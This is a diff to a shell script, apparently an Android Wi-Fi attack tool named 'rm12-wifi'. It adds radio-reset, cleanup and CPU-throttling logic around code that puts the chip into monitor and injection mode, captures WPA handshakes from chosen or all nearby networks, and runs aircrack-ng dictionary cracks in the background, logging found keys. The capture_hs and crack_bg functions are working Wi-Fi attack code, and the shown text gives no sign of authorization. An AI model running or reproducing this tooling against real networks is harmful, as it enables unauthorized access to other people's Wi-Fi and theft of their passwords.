@@ -58,13 +58,20 @@ android_wifi_set() {
 android_wifi_reconnect() {
     local round i
     for round in 1 2; do
-        android_wifi_set disabled; sleep 2
-        android_wifi_set enabled;  sleep 1
+        android_wifi_set disabled; sleep 3
+        android_wifi_set enabled;  sleep 2
         run_android_cmd wifi start-scan >/dev/null 2>&1 || true
         i=0
-        while [ "$i" -lt 40 ]; do
-            ip -4 addr show wlan0 2>/dev/null | grep -q "inet " && return 0
-            sleep 0.25; i=$((i + 1))
+        while [ "$i" -lt 60 ]; do
+            # Wait for the per-network DEFAULT ROUTE to be installed, not merely an
+            # IP lease. Apps route via the wlan0 table; after monitor work netd can
+            # lease an IP but lag on installing the default route, leaving browsers/
+            # Play with no path (traffic silently falls back to cellular). The route
+            # being present is the real "apps can reach the internet" signal.
+            if ip route show table all 2>/dev/null | grep -i wlan0 | grep -qi default; then
+                return 0
+            fi
+            sleep 0.5; i=$((i + 1))
         done
     done
     return 1
@@ -301,18 +308,56 @@ cmd_tune() {
     echo "[OK] Tuned wlan0 + Hidden STA tx_freq to ${freq} MHz."
 }
 
+# Kill ONLY recon processes (capture / deauth / crack). NEVER system, UI, camera
+# or framework processes. The freeze this session came from killing system
+# processes during a panic; recovery must never do that again. This is the only
+# process-killing the tool ever does.
+stop_recon_procs() {
+    local p
+    for p in aireplay-ng airodump-ng mdk4 hcxdumptool hcxlabtool aircrack-ng; do
+        pkill -9 -x "$p" >/dev/null 2>&1 || true
+    done
+    rm -f /data/local/tmp/.rm12crack_*.sh 2>/dev/null || true
+    rmdir /data/local/tmp/.rm12crack.lock 2>/dev/null || true
+}
+
+# Detect the pre-freeze signature from the kernel log: the wlan chip firmware
+# spamming wake interrupts (seen in pstore as repeated hif_wake_interrupt_handler
+# on irq 340) because it was left in a stuck monitor state. If it's still
+# storming after a teardown, force ONE bounded firmware reinit. Returns 1 if it
+# had to act, so the caller can re-settle Wi-Fi. Bounded, never recurses.
+verify_radio_clean() {
+    local n
+    n=$(dmesg 2>/dev/null | tail -250 | grep -c "hif_wake_interrupt_handler")
+    if [ "${n:-0}" -gt 25 ]; then
+        echo "[!] wlan chip still firing wake interrupts ($n recent) — forcing firmware reinit..."
+        ip link set wlan0 down >/dev/null 2>&1 || true
+        echo 0 > "$CON_NODE" 2>/dev/null || true
+        sleep 2
+        ip link set wlan0 up   >/dev/null 2>&1 || true
+        sleep 2
+        return 1
+    fi
+    return 0
+}
+
 cmd_managed() {
-    echo "[*] Restoring wlan0 to managed STA mode..."
+    echo "[*] Restoring wlan0 to managed STA mode (full radio reset)..."
+    # 1. Stop anything still touching the radio, then unload the injector.
+    stop_recon_procs
     rmmod rm12_mon_inject >/dev/null 2>&1 || true
     sleep 1
-    ip link set wlan0 down >/dev/null 2>&1 || true
-    echo 0 > "$CON_NODE" 2>/dev/null || true
-    sleep 1
-    if [ "$(cat "$CON_NODE" 2>/dev/null)" != "0" ]; then
+    # 2. Force con_mode solidly back to 0 (STA) with the interface down, retrying
+    #    so a stuck transition can't leave the chip in monitor firing wake IRQs.
+    local tries=0
+    while [ "$tries" -lt 4 ]; do
         ip link set wlan0 down >/dev/null 2>&1 || true
         echo 0 > "$CON_NODE" 2>/dev/null || true
         sleep 1
-    fi
+        [ "$(cat "$CON_NODE" 2>/dev/null)" = "0" ] && break
+        tries=$((tries + 1))
+    done
+    # 3. Hand back to the Wi-Fi framework, which reloads mission-mode firmware.
     if is_chroot; then
         android_wifi_set disabled; sleep 1; android_wifi_set enabled
         echo "[OK] Managed mode restored & Android Wi-Fi re-enabled."
@@ -321,7 +366,22 @@ cmd_managed() {
     else
         echo "[OK] Managed mode restored & Wi-Fi re-enabled (not associated yet — no saved network in range, or give it a moment)."
     fi
+    # 4. Confirm the chip isn't still storming wake IRQs; self-heal once if it is.
+    if ! verify_radio_clean; then
+        android_wifi_set enabled >/dev/null 2>&1 || true
+        is_chroot || android_wifi_reconnect >/dev/null 2>&1 || true
+    fi
     cmd_status
+}
+
+# Safe panic button: stop ALL recon activity and restore managed Wi-Fi with a
+# full radio reset. Touches ONLY recon processes — never system/UI/camera.
+cmd_cleanup() {
+    echo "[*] rm12-wifi cleanup — stopping ALL recon (capture / deauth / crack)..."
+    stop_recon_procs
+    rm -f "$CHROOT"/root/.ckjob_*.cap 2>/dev/null || true
+    cmd_managed
+    echo "[OK] Cleanup complete — only recon processes were touched, nothing system-level."
 }
 
 cmd_health() {
@@ -623,7 +683,10 @@ APS_TMP="/data/local/tmp/.rm12_aps"
 SDCARD_CAP="/sdcard/RM12/captured"
 
 run_chroot() {
-    chroot "$CHROOT" /usr/bin/env -i PATH=/usr/sbin:/usr/bin:/sbin:/bin HOME=/root TERM=dumb sh -c "$1"
+    # TMPDIR is forced onto the chroot's /root/rm12hs, which lives on /data flash
+    # (persistent), so neither our scratch nor the tools' own temp files (hcx,
+    # aircrack, mktemp) ever land on a RAM-backed tmpfs and bog the phone.
+    chroot "$CHROOT" /usr/bin/env -i PATH=/usr/sbin:/usr/bin:/sbin:/bin HOME=/root TERM=dumb TMPDIR=/root/rm12hs sh -c "mkdir -p /root/rm12hs 2>/dev/null; $1"
 }
 
 # Enter monitor+TX with a GUARANTEED-live RX path.
@@ -680,20 +743,31 @@ clients_of() {
 # immediately instead of waiting out a dictionary run. Cracks a private copy so
 # a later capture can't clobber it; writes the result to a log on /sdcard.
 crack_bg() {   # bssid savedcap(android) wordlist(chroot) nicename
-    local bssid="$1" acap="$2" wl="$3" nm="$4" ts job log runner launcher
+    local bssid="$1" acap="$2" wl="$3" nm="$4" ts job log runner launcher cores
     [ -f "$acap" ] || { echo "[i] crack skipped (no saved cap)"; return 1; }
+    # HARD CPU GUARDRAIL (never starve the phone UI): aircrack-ng otherwise grabs
+    # every core at full priority. Cap it to a couple of cores (-p), run it at the
+    # lowest priority (nice 19), and serialize via a lock so mass mode can't stack
+    # N full-CPU cracks in parallel. On an 8-core phone 2 cores for cracking leaves
+    # 6 for the UI; override with RM12_CRACK_CORES.
+    cores="${RM12_CRACK_CORES:-2}"
     ts=$(date +%Y%m%d-%H%M%S)
     job="/root/.ckjob_${ts}.cap"
     log="$SDCARD_CAP/crack_${nm}_${ts}.log"
     cp "$acap" "$CHROOT$job" 2>/dev/null || return 1
     case "$wl" in
-        *.gz) launcher="zcat '$wl' | aircrack-ng -w - -b $bssid '$job' 2>/dev/null" ;;
-        *)    launcher="aircrack-ng -w '$wl' -b $bssid '$job' 2>/dev/null" ;;
+        *.gz) launcher="zcat '$wl' | nice -n 19 aircrack-ng -p $cores -w - -b $bssid '$job' 2>/dev/null" ;;
+        *)    launcher="nice -n 19 aircrack-ng -p $cores -w '$wl' -b $bssid '$job' 2>/dev/null" ;;
     esac
     runner="/data/local/tmp/.rm12crack_${ts}_$$.sh"
     {
         echo '#!/system/bin/sh'
-        echo "echo \"[crack] start \$(date)  net=$nm  bssid=$bssid  wordlist=$(basename "$wl")\" > '$log'"
+        echo "echo \"[crack] queued \$(date)  net=$nm\" > '$log'"
+        # serialize: only one crack runs at a time (others wait on the lock)
+        echo "L=/data/local/tmp/.rm12crack.lock; t=0"
+        echo "while ! mkdir \"\$L\" 2>/dev/null; do t=\$((t+1)); [ \$t -gt 1800 ] && break; sleep 2; done"
+        echo "trap 'rmdir \"\$L\" 2>/dev/null' EXIT INT TERM"
+        echo "echo \"[crack] start \$(date)  bssid=$bssid  wordlist=$(basename "$wl")  (cores=$cores nice=19 serialized)\" >> '$log'"
         echo "chroot $CHROOT /usr/bin/env -i PATH=/usr/sbin:/usr/bin:/sbin:/bin HOME=/root sh -c \"$launcher\" 2>/dev/null | grep -iE 'KEY FOUND|Passphrase not' >> '$log'"
         echo "grep -qi 'KEY FOUND' '$log' || echo '[crack] key not in wordlist' >> '$log'"
         echo "echo \"[crack] done \$(date)\" >> '$log'"
@@ -701,9 +775,9 @@ crack_bg() {   # bssid savedcap(android) wordlist(chroot) nicename
     } > "$runner"
     chmod 755 "$runner" 2>/dev/null
     if command -v setsid >/dev/null 2>&1; then
-        setsid sh "$runner" >/dev/null 2>&1 </dev/null &
+        setsid nice -n 19 sh "$runner" >/dev/null 2>&1 </dev/null &
     else
-        nohup sh "$runner" >/dev/null 2>&1 </dev/null &
+        nohup nice -n 19 sh "$runner" >/dev/null 2>&1 </dev/null &
     fi
     echo "[*] Cracking in background (Wi-Fi restores now). Result -> $log"
 }
@@ -717,7 +791,7 @@ crack_bg() {   # bssid savedcap(android) wordlist(chroot) nicename
 validate_hs() {   # capfile(chroot) bssid essid [verbose]
     local bssid="$2" verbose="$4" tb hit
     tb=$(echo "$bssid" | tr -d ':' | tr 'ABCDEF' 'abcdef')
-    hit=$(run_chroot "T=\$(mktemp 2>/dev/null || echo /tmp/.rm12v.22000); hcxpcapngtool -o \$T '$1' >/dev/null 2>&1; awk -F'*' -v b='$tb' 'tolower(\$4)==b && \$1==\"WPA\"{print \$2; exit}' \$T 2>/dev/null; rm -f \$T")
+    hit=$(run_chroot "T=\$(mktemp 2>/dev/null || echo /root/rm12hs/.rm12v.22000); hcxpcapngtool -o \$T '$1' >/dev/null 2>&1; awk -F'*' -v b='$tb' 'tolower(\$4)==b && \$1==\"WPA\"{print \$2; exit}' \$T 2>/dev/null; rm -f \$T")
     if [ -n "$hit" ]; then
         if [ -n "$verbose" ]; then
             case "$hit" in
@@ -770,8 +844,8 @@ capture_hs() {   # bssid channel essid [wordlist]
         timeout 125 airodump-ng wlan0 -w $CHROOT_HS/hs --ignore-negative-one --output-format pcap -c $ch --bssid $bssid --update 2 >/dev/null 2>&1 &
         AD=\$!; trap 'kill \$AD 2>/dev/null' EXIT INT TERM;
         confirm(){ aircrack-ng $CHROOT_HS/hs-01.cap 2>/dev/null | grep -q '1 handshake' || return 1;
-                   hcxpcapngtool -o /tmp/.ichk $CHROOT_HS/hs-01.cap >/dev/null 2>&1;
-                   awk -F'*' -v b=$tb 'tolower(\$4)==b && \$1==\"WPA\"{f=1} END{exit !f}' /tmp/.ichk 2>/dev/null; };
+                   hcxpcapngtool -o $CHROOT_HS/.ichk $CHROOT_HS/hs-01.cap >/dev/null 2>&1;
+                   awk -F'*' -v b=$tb 'tolower(\$4)==b && \$1==\"WPA\"{f=1} END{exit !f}' $CHROOT_HS/.ichk 2>/dev/null; };
         T0=\$(date +%s); END=\$((T0+115)); got=0; rnd=0;
         sleep 4;
         while [ \$(date +%s) -lt \$END ]; do
@@ -909,7 +983,7 @@ cmd_hs_check() {   # capfile [bssid] [essid]
     esac
     run_chroot "[ -f '$cc' ]" || { echo "[!] cap not found: $cf"; return 1; }
     if [ -z "$bssid" ]; then
-        l=$(run_chroot "hcxpcapngtool -o /tmp/.c22 '$cc' >/dev/null 2>&1; awk -F'*' '\$1==\"WPA\"{print \$4\"\t\"\$6; exit}' /tmp/.c22 2>/dev/null; rm -f /tmp/.c22")
+        l=$(run_chroot "hcxpcapngtool -o /root/rm12hs/.c22 '$cc' >/dev/null 2>&1; awk -F'*' '\$1==\"WPA\"{print \$4\"\t\"\$6; exit}' /root/rm12hs/.c22 2>/dev/null; rm -f /root/rm12hs/.c22")
         tb=$(echo "$l" | cut -f1)
         [ -n "$tb" ] && bssid=$(echo "$tb" | sed 's/\(..\)/\1:/g; s/:$//')
         eh=$(echo "$l" | cut -f2)
@@ -973,12 +1047,13 @@ case "${1:-status}" in
     handshake|hs) cmd_handshake "$2" "$3" ;;
     hs-check|check) cmd_hs_check "$2" "$3" "$4" ;;
     managed) cmd_managed ;;
+    cleanup|panic|stop) cmd_cleanup ;;
     health)  cmd_health ;;
     safety)  cmd_safety ;;
     ota)     cmd_ota "$2" ;;
     reset)   cmd_reset ;;
     *)
-        echo "Usage: rm12-wifi <status | scan-rank | scan-aps | handshake [ssid|bssid|all] [wordlist] | hs-check <cap> [bssid] [essid] | mon [auto|ch|freq] [fps] | tx-rate <1-1000> | tune <ch|freq> | hop | health | safety | ota [status|block|unblock] | managed | reset>"
+        echo "Usage: rm12-wifi <status | scan-rank | scan-aps | handshake [ssid|bssid|all] [wordlist] | hs-check <cap> [bssid] [essid] | mon [auto|ch|freq] [fps] | tx-rate <1-1000> | tune <ch|freq> | hop | health | safety | ota [status|block|unblock] | managed | cleanup | reset>"
         exit 1
         ;;
 esac
